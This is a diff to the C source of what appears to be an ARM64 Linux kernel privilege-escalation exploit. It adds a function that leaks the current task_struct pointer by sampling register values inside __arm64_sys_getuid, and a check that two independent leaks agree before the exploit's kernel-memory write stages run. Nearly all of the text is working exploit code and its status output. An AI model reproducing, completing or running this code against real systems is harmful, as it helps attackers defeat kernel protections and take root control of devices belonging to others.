@@ -927,6 +927,39 @@ static uint64_t leak_cred(void)
     return bv;
 }
 
+/* Independent current-task leak from __arm64_sys_getuid:
+ * +0x00 mrs x8, sp_el0; +0x04 adrp; +0x08 ldr x8,[x8,#0x7e8].
+ * At +0x04/+0x08 x8 is task_struct* (not yet replaced by cred). */
+static int leak_current_getuid(uint64_t g_text, uint64_t *out)
+{
+    enum { N = 300000 };
+    struct prec *rs = calloc(N, sizeof(*rs));
+    uint64_t vals[128]; int cnt[128]; int nv = 0;
+    int i, k, n, best = 0, window = 0;
+    uint64_t bv = 0, lo = g_text + 0x5bb88ULL;
+    if (!rs) return 0;
+    n = collect(rs, N, 4);
+    if (n < 0) { free(rs); return 0; }
+    for (i = 0; i < n; i++) {
+        uint64_t off = rs[i].ip - lo, v;
+        if (off > 0x18) continue;
+        window++;
+        if (off != 4 && off != 8) continue;
+        v = rs[i].x8;
+        if (!is_task_ptr(v)) continue;
+        for (k = 0; k < nv; k++) if (vals[k] == v) break;
+        if (k == nv) { if (nv >= 128) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
+        cnt[k]++;
+        if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
+    }
+    free(rs);
+    printf("[getuid-current] n=%d window=%d candidates=%d best=%d value=0x%llx\n",
+           n, window, nv, best, (unsigned long long)bv);
+    if (!bv || best < 2) return 0;
+    *out = bv;
+    return 1;
+}
+
 /* record samples of another thread (tid) for dur_ms while it does syscalls */
 static int collect_tid(pid_t tid, struct prec *out, int max, int dur_ms)
 {
@@ -1433,12 +1466,22 @@ int main(int argc, char **argv)
     }
     {
         uint64_t first = g_cur;
+        uint64_t gu = 0;
         if (!leak_current_v2() || g_cur != first) {
             printf("[!] current unstable or second sample failed - refusing every write stage\n");
             mark("current-unstable-fail-closed");
             return 2;
         }
         printf("[+] current confirmed twice: 0x%llx\n", (unsigned long long)g_cur);
+        if (!leak_current_getuid(g_text, &gu) || gu != first) {
+            printf("[!] independent getuid leak absent/disagrees: sched=0x%llx getuid=0x%llx - refusing writes\n",
+                   (unsigned long long)first, (unsigned long long)gu);
+            mark("current-dual-disagree-fail-closed");
+            return 2;
+        }
+        printf("[+] dual current agreement: __schedule=0x%llx getuid=0x%llx\n",
+               (unsigned long long)first, (unsigned long long)gu);
+        mark("current-dual-confirmed");
     }
 
     /* waiter->task is only consumed by wake_up_process() in the
